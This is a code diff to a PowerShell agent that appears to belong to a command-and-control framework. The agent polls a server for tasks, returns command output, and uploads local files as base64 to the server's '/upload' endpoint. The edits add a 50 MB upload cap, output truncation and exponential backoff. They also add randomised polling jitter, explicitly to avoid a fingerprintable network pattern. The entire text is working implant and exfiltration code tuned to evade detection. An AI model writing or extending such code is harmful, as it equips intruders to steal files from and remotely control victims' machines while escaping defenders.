@@ -3,18 +3,27 @@ __PARADIGM_TLS_INIT__
     $sleepTime = 2
     $failCount = 0
     $maxFails  = 5
+    $maxOutput = 512000  # truncate command output beyond 500 KB to avoid OOM / JSON errors
+    $maxUploadBytes = 50 * 1024 * 1024  # 50 MB upload cap (base64 expands ~1.33x)
     $uaHeaders = @{ "User-Agent" = "__PARADIGM_USER_AGENT__" }
 
     function Invoke-UploadFile($filePath) {
-
+        $fileInfo = Get-Item $filePath
+        if ($fileInfo.Length -gt $maxUploadBytes) {
+            throw "File too large ($([math]::Round($fileInfo.Length / 1MB, 1)) MB). Max upload size is $([math]::Round($maxUploadBytes / 1MB)) MB."
+        }
         $bytes    = [System.IO.File]::ReadAllBytes($filePath)
         $b64      = [Convert]::ToBase64String($bytes)
-        $baseName = (Get-Item $filePath).Name
+        $baseName = $fileInfo.Name
         $body  = @{ filename = $baseName; content = $b64 } | ConvertTo-Json -Compress
         Invoke-RestMethod -Uri "$server/upload" -Method Post -ContentType "application/json" -Body $body -Headers $uaHeaders -ErrorAction Stop
     }
 
     function Post-Result($id, $ok, $result) {
+        # Truncate oversized output to prevent JSON serialization failures
+        if ($result -and $result.Length -gt $maxOutput) {
+            $result = $result.Substring(0, $maxOutput) + "`n`n[...truncated at $maxOutput chars]"
+        }
         $cwd = (Get-Location).Path
         $body = @{
             id     = $id
@@ -86,12 +95,16 @@ __PARADIGM_TLS_INIT__
         try {
             # Heartbeat
             Check-In
+            $failCount = 0  # any successful server contact resets the counter
 
             $resp = Invoke-WebRequest -UseBasicParsing -Uri "$server/inwards?id=$agentId" -Method Get -Headers $uaHeaders -ErrorAction Stop
-            $failCount = 0
 
             if ($resp.StatusCode -eq 204 -or -not $resp.Content) {
-                Start-Sleep -Seconds $sleepTime
+                # Add jitter: +/-20% to avoid fingerprintable polling cadence
+                $jitter = $sleepTime * 0.2
+                $actual = $sleepTime + (Get-Random -Minimum (-$jitter) -Maximum $jitter)
+                if ($actual -lt 0.1) { $actual = 0.1 }
+                Start-Sleep -Seconds $actual
                 continue
             }
             $data = $resp.Content | ConvertFrom-Json
@@ -164,6 +177,8 @@ __PARADIGM_TLS_INIT__
                 Write-Host "Server unreachable $maxFails times in a row. Exiting."
                 break
             }
-            Start-Sleep -Seconds 2
+            # Exponential backoff capped at 60s: sleepTime * 2^(failCount-1)
+            $backoff = [math]::Min($sleepTime * [math]::Pow(2, $failCount - 1), 60)
+            Start-Sleep -Seconds $backoff
         }
     }
